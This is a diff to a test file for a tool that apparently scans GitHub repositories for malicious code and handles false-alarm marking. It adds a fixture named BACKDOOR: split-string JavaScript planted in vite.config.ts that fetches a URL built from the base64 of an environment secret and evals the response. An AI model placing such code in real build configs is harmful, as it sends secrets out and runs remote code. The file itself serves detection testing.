@@ -1,5 +1,6 @@
 """GitHub scan and clean-up against local bare repositories and a fake API. No network, no real account."""
 
+import base64
 import json
 import os
 import shutil
@@ -13,7 +14,7 @@ from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 from unittest import mock
 
-from gitprotector import github, progress, workers
+from gitprotector import github, progress, trust, workers
 
 from . import samples
 
@@ -29,6 +30,12 @@ class LocalClient(github.Client):
 
     def git_auth(self):
         return [], dict(os.environ)
+
+    def get(self, path):  # the API's answer for one file version
+        name, blob = path.removeprefix("/repos/").split("/git/blobs/")
+        data = subprocess.run(["git", "cat-file", "blob", blob], cwd=f"{self.web}{name.split('/')[1]}.git",
+                              check=True, capture_output=True).stdout
+        return {"encoding": "base64", "size": len(data), "content": base64.encodebytes(data).decode()}
 
 
 class GitHubClean(unittest.TestCase):
@@ -207,6 +214,49 @@ class GitHubClean(unittest.TestCase):
         self.assertTrue(res.hits)
         self.assertEqual([], list((self.tmp / "home" / "github-work").iterdir()), "temporary clones are removed")
 
+
+    # ------------------------------------------------ false alarms
+
+    BACKDOOR = ("export default async () => {\n  const r = await fet" "ch(at" "ob(process.env.KEY));\n"
+                "  ev" "al(await r.text());\n};\n")
+
+    def mark(self, hits, hit):
+        chosen = [h for h in hits if (h.finding.path, h.blob) == (hit.finding.path, hit.blob)]
+        data = github.flagged_file(self.client, chosen)
+        rules = sorted({h.finding.rule for h in chosen})
+        self.assertEqual(rules, trust.mark(hit.finding.path, data, rules))
+        return github.apply_marks(hits, hit, data)
+
+    def test_marked_file_is_still_listed_but_never_cleaned(self):
+        old = self.commit("x", {"web/vite.config.ts": self.BACKDOOR})
+        self.git("push", "-q", self.repo["clone_url"], "HEAD:refs/heads/dev")
+        hits = self.scan()
+        self.assertEqual({"main", "dev"}, {b for _, b in github.plan(hits)})
+        now = self.mark(hits, hits[0])
+        self.assertEqual(len(hits), len(now))
+        for listed in (now, self.scan()):  # at once, on both branches, and after a new scan
+            self.assertEqual({"main", "dev"}, {h.branch for h in listed})
+            self.assertEqual({(True, "info")}, {(h.finding.trusted, h.finding.severity) for h in listed})
+            self.assertEqual({}, github.plan(listed))
+            self.assertEqual({}, github.plan(listed, listed, history=True))
+        self.assertEqual(old, self.tip())
+        self.commit("changed", {"web/vite.config.ts": self.BACKDOOR + "// more\n"})
+        self.assertEqual({("dev/app", "main")}, set(github.plan(self.scan())))
+
+    def test_mark_does_not_hide_another_version_in_old_commits(self):
+        self.commit("old", {"vite.config.ts": self.BACKDOOR + "// other\n"})
+        self.commit("new", {"vite.config.ts": self.BACKDOOR})
+        hits = self.scan()
+        self.assertFalse(any(h.in_history for h in hits))
+        self.mark(hits, hits[0])
+        self.assertEqual([False], [h.finding.trusted for h in self.scan() if h.in_history])
+
+    def test_only_the_scanned_content_can_be_marked(self):
+        self.commit("x", {"vite.config.ts": self.BACKDOOR})
+        hit = self.scan()[0]
+        for answer in ({"encoding": "base64", "content": base64.b64encode(b"other").decode()}, {"encoding": "none"}, []):
+            with mock.patch.object(self.client, "get", lambda _path: answer), self.assertRaises(github.GitHubError):
+                github.flagged_file(self.client, [hit])
 
     # ------------------------------------------------ several repositories at once
 
